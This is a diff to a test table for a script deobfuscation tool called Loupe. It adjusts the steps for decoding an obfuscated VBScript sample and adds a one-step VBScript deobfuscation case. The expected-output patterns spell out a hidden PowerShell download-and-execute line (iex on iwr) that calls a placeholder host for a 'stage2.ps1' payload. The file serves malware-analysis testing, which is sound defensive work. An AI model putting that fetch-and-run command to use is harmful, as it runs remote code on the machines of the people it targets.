@@ -107,23 +107,31 @@ const EXAMPLES = [
     autoReaches: false,
   },
   {
-    // VBScript has no decoder: StrReverse and Replace() are folded by hand.
+    // By hand: each literal decoded in its place, then the call around it
+    // unwrapped. Auto runs Loupe's VBScript evaluator, which does it all.
     file: 'examples/windows-scripts/vbs-chr-strreverse.vbs',
     style: 'VBScript Chr() codes, StrReverse and Replace() junk',
     steps: [
       { op: 'char-codes' },
-      // Select the reversed literal, reverse it in place, then delete the
-      // StrReverse( … ) call around it by hand.
-      { op: 'reverse', scope: sel('"dilavni.elpmaxe.sdaolnwod"'), edit: edit('StrReverse("downloads.example.invalid")', '"downloads.example.invalid"') },
-      // Select the Replace() call, take the junk out of it, then delete
-      // what is left of the call by hand.
-      { op: 'replace', params: { find: '@', with: '' }, scope: sel('Replace("/s@ta@ge@2.p@s1", "@", "")'), edit: edit('Replace("/stage2.ps1", "", "")', '"/stage2.ps1"') },
+      { op: 'reverse', scope: sel('"dilavni.elpmaxe.sdaolnwod"') },
+      { op: 'unwrap-call', params: { name: 'StrReverse' }, scope: sel('StrReverse("downloads.example.invalid")') },
+      { op: 'replace', params: { find: '@', with: '' }, scope: sel('Replace("/s@ta@ge@2.p@s1", "@", "")') },
+      { op: 'unwrap-call', params: { name: 'Replace' }, scope: sel('Replace("/stage2.ps1", "", "")') },
       { op: 'fold-concat', params: { lang: 'vbs' } },
     ],
-    handEdits: 2,
+    handEdits: 0,
     expect: /u = "https:\/\/downloads\.example\.invalid\/stage2\.ps1"/,
     indicator: 'https://downloads.example.invalid/stage2.ps1',
-    autoReaches: false,
+    autoReaches: true,
+  },
+  {
+    file: 'examples/windows-scripts/vbs-chr-strreverse.vbs',
+    style: 'VBScript Chr() codes, StrReverse and Replace() junk, in one step',
+    steps: [{ op: 'deob-vbs' }],
+    handEdits: 0,
+    expect: /sh\.Run "powershell -NoProfile -c ""iex \(iwr 'https:\/\/downloads\.example\.invalid\/stage2\.ps1'\)""", 0, False/,
+    indicator: 'https://downloads.example.invalid/stage2.ps1',
+    autoReaches: true,
   },
 ];
 
